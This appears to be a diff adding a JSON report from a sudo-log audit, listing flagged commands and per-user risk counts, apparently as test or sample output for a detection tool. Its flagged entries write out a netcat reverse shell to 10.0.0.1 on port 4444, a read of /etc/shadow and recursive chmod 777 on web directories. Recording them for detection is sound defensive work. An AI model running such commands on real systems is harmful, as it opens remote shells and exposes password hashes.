@@ -1,0 +1,68 @@
+{
+    "total_sudo_commands": 1150,
+    "root_executions": 1150,
+    "suspicious_executions": [
+        {
+            "user": "developer1",
+            "command": "sudo chmod -R 777 /var/www",
+            "tty": "pts/2"
+        },
+        {
+            "user": "developer1",
+            "command": "sudo chmod -R 777 /var/www/app",
+            "tty": "pts/2"
+        },
+        {
+            "user": "developer1",
+            "command": "sudo chmod -R 777 /var/www/app",
+            "tty": "pts/2"
+        },
+        {
+            "user": "developer1",
+            "command": "sudo chmod -R 777 /var/www/app",
+            "tty": "pts/2"
+        },
+        {
+            "user": "developer1",
+            "command": "sudo chmod -R 777 /var/www/app",
+            "tty": "pts/2"
+        },
+        {
+            "user": "qa_tester",
+            "command": "sudo nc -e bash 10.0.0.1 4444",
+            "tty": "pts/0"
+        },
+        {
+            "user": "j_smith",
+            "command": "sudo cat /etc/shadow",
+            "tty": "pts/1"
+        }
+    ],
+    "top_users": [
+        {
+            "username": "sysadmin",
+            "total_commands": 650,
+            "high_risk_commands": 0
+        },
+        {
+            "username": "developer1",
+            "total_commands": 310,
+            "high_risk_commands": 5
+        },
+        {
+            "username": "user_demo",
+            "total_commands": 188,
+            "high_risk_commands": 0
+        },
+        {
+            "username": "qa_tester",
+            "total_commands": 1,
+            "high_risk_commands": 1
+        },
+        {
+            "username": "j_smith",
+            "total_commands": 1,
+            "high_risk_commands": 1
+        }
+    ]
+}
